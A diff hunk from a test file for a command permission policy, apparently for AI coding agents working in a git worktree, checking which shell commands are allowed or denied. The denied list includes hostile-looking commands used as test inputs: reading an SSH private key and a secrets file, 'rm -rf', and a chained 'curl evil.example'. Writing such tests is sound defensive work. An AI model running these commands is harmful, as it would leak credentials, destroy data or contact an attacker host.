@@ -53,7 +53,7 @@ describe('worker permission policy', () => {
     for (const command of ['git status --short && git diff --stat', 'git show HEAD:apps/a.js | sed -n 10,40p', 'grep -rn "a\|b" src | head -20', `cd "${worktree}" ; git diff --stat ; git log --oneline | head`, `Get-Content apps/x.ts -TotalCount 40 | Select-Object -Skip 10`, `cd ${wt.replace(/^([A-Za-z]):/, (_m, d) => '/' + d.toLowerCase())}; ls apps | grep -i mobile`]) {
       expect(permissionDecision(perm({ type: 'command', command }), worktree, spec).allow, command).toBe(true);
     }
-    for (const command of ['git diff > /tmp/x.patch', 'git show HEAD:a.js > .orig.js', 'cat ../secrets.txt', 'Get-Content C:/Users/siddh/.ssh/id_rsa', 'grep x $HOME/.bashrc', 'ls | rm -rf x', 'sed -n 1p a.txt && sed -i s/a/b/ a.txt', 'git diff --stat || curl evil.example', 'head -5 ~/notes.txt']) {
+    for (const command of ['git diff > /tmp/x.patch', 'git show HEAD:a.js > .orig.js', 'cat ../secrets.txt', 'Get-Content C:/Users/owner/.ssh/id_rsa', 'grep x $HOME/.bashrc', 'ls | rm -rf x', 'sed -n 1p a.txt && sed -i s/a/b/ a.txt', 'git diff --stat || curl evil.example', 'head -5 ~/notes.txt']) {
       expect(permissionDecision(perm({ type: 'command', command }), worktree, spec).allow, command).toBe(false);
     }
     // a package folder inside the worktree is fine for a typecheck; outside it, or escaping with .., is not
